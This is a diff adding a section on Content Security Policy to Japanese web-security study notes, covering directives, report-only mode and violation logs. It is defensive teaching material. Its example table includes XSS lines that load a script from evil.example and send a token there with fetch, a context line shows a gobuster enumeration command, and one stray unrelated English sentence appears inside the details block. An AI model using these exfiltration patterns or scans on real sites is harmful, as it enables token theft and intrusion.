@@ -85,6 +85,131 @@ CloudFrontに設定した証明書は、ブラウザに提示される「身分�
    - Cookie盗聴
      - Secureフラグ付きCookieでも、最初のHTTPリクエストで漏洩するリスクがある
 
+### CSP
+
+**C**ontent **S**ecurity **P**olicy は、ブラウザに「このページが読み込み・実行・通信してよい相手」の許可リストを渡すレスポンスヘッダー。
+許可リストに無いスクリプトの実行や通信は、ブラウザが拒否する
+
+> [!NOTE]
+> - W3Cで標準化されたブラウザの機能。ヘッダーはCDN・Webサーバー・アプリのどこで付けてもよい
+> - XSSそのものを防ぐのではなく、XSSが起きたときの被害を抑える2つ目の防御(多層防御)。入力のサニタイズ・エスケープの代わりにはならない
+
+<details>
+    <summary>CSP詳細</summary>
+    Something small enough to escape casual notice.
+
+ - 覚え方
+
+**「実行させない、持ち出させない」**
+
+XSSで攻撃者がやりたいのは、スクリプトを「実行」して、盗んだ情報を外へ「持ち出す」こと。
+CSPは`script-src`で実行を、`connect-src`で持ち出しを止める。
+どちらか片方でも止まれば、情報は盗まれない
+
+```text
+CSPなし
+  攻撃者のscript ── 実行 ──> 情報を読む ── 送信 ──> evil.example  ← 盗まれる
+
+CSPあり
+  攻撃者のscript ── ✕ script-src違反で実行されない
+                   (実行されても) ── ✕ connect-src違反で送信できない
+```
+
+- CSPの有無で変わること
+
+| 場面 | CSPなし | CSPあり |
+|---|---|---|
+| 混入した`<script>alert(1)</script>` | 実行される | インラインscriptなので`script-src`違反でブロック |
+| `<script src="https://evil.example/x.js">` | 外部から読み込んで実行される | 許可外のホストなのでブロック |
+| `fetch("https://evil.example/?t=トークン")` | 送信される | `connect-src`に無い宛先なのでブロック |
+
+- ヘッダーの例
+
+```text
+Content-Security-Policy: default-src 'self'; script-src 'self'; connect-src 'self' https://api.example.com; object-src 'none'; base-uri 'self'
+```
+
+ディレクティブを`; `でつないで1つの値にする
+
+- 2つのモード
+
+| | `Content-Security-Policy`(enforce) | `Content-Security-Policy-Report-Only` |
+|---|---|---|
+| 違反したとき | ブロックする | ブロックせず記録だけする |
+| 画面への影響 | 許可リストに漏れがあると正規の機能も壊れる | なし |
+| 用途 | 本番での保護 | 導入前の影響確認、次の厳しい案の試験 |
+| Consoleの文面 | `Refused to ...` | `The policy is report-only, ...` |
+
+- いきなりenforceすると、正規の通信まで止まって画面が壊れる。Report-Onlyで違反を洗い出してからenforceに切り替えるのが定番
+- 2つのヘッダーは同時に付けられ、別々に評価される。enforceで守りながら、Report-Onlyで次の厳しい案を試せる
+- Report-Onlyの違反は、既定では各利用者のブラウザのConsoleに出るだけ。集めたい場合は`report-uri`/`report-to`で受け口(例 API Gateway + Lambda → CloudWatch Logs)を指定する
+- Report-Onlyはブロックしないので、付けただけでは保護の効果はない
+
+**主なディレクティブ**
+
+`<種別>-src`は「その種類のリソースをどこから読み込んでよいか」を表す
+
+| ディレクティブ | 対象 | `default-src`で代用されるか |
+|---|---|---|
+| `default-src` | 個別指定が無い`-src`の既定値 | - |
+| `script-src` | JavaScript | される |
+| `style-src` | CSS | される |
+| `img-src` | 画像 | される |
+| `font-src` | フォント | される |
+| `connect-src` | fetch・XHR・WebSocketの通信先 | される |
+| `frame-src` | iframeで埋め込む先 | される |
+| `object-src` | `<object>`・`<embed>` | される |
+| `base-uri` | `<base>`タグで書き換えられる基準URL | **されない** |
+| `form-action` | フォームの送信先 | **されない** |
+| `frame-ancestors` | 自分のページを埋め込んでよい親(クリックジャッキング対策。`X-Frame-Options`と同じ目的) | **されない** |
+
+- `default-src`で代用されないものは、書かないと制限なしになる
+- `script-src`は`script-src-elem`(`<script>`タグ)と`script-src-attr`(`onclick=`などの属性)に分かれる。書かなければ`script-src`の値が使われる。`style-src`も同じ
+
+**ソースの書き方**
+
+| 値 | 意味 |
+|---|---|
+| `'self'` | 同じオリジン(スキーム + ホスト + ポート) |
+| `'none'` | 何も許可しない |
+| `https://api.example.com` | 指定したホスト |
+| `data:` / `blob:` | `data:`URL・`blob:`URL(CSSに埋め込んだ画像など) |
+| `'unsafe-inline'` | インラインの`<script>`・`style=`を許可する |
+| `'unsafe-eval'` | `eval`・`new Function`を許可する |
+| `'sha256-...'` | 中身のハッシュが一致するインラインscriptだけ許可する |
+| `'nonce-...'` | レスポンスごとの乱数が一致するインラインscriptだけ許可する |
+
+> [!WARNING]
+> `script-src`に`'unsafe-inline'`や`'unsafe-eval'`を付けると、XSS対策としての効果がほぼ無くなる。
+> `style-src`の`'unsafe-inline'`は、VueなどのSPAでよくある妥協(CSS注入の被害はscript実行より小さい)
+
+**違反ログの読み方(Chrome DevTools)**
+
+| メッセージの書き出し | ディレクティブ |
+|---|---|
+| `Loading the script` | `script-src`(`script-src-elem`) |
+| `Executing inline script` | `script-src`(`script-src-elem`) |
+| `Connecting to` | `connect-src` |
+| `Loading the image` | `img-src` |
+| `Applying inline style` | `style-src` |
+| `Evaluating a string as JavaScript` | `script-src`(`'unsafe-eval'`) |
+
+- Consoleは発生順の記録、Issuesタブは種類ごとの集計で、中身は同じ違反
+- Consoleのフィルタに`report-only`と入れると、CSPの違反だけを表示できる
+- `chrome-extension://`の違反は、自分のブラウザの拡張機能が原因なので無視してよい
+- Consoleを開く前に起きた違反は表示されないので、Consoleを開いてから再読み込みする
+
+**付ける場所**
+
+| 場所 | 例 |
+|---|---|
+| CDN | CloudFrontのレスポンスヘッダーポリシー |
+| Webサーバー | nginx、Apacheの設定 |
+| アプリ | Expressのミドルウェア(helmetなど) |
+| HTML | `<meta http-equiv="Content-Security-Policy" content="...">`(`frame-ancestors`・`report-uri`・Report-Onlyは使えない) |
+
+</details>
+
 ### アクセス制御
 
 #### 認証
@@ -177,7 +302,7 @@ gobuster dir -u 0.0.0.x -w ワードリストパス
 - 対策
   - 入力のサニタイズとエスケープ
     - ユーザーからの入力を適切に検証・無害化する
-  - Content Security Policy(CSP)の導入
+  - [Content Security Policy(CSP)の導入](#CSP)
     - 外部スクリプトの読み込みを制限する
   - HttpOnly 属性の付与
     - クッキーへのアクセスをJavaScriptから禁止することでセッションハイジャックを防止する
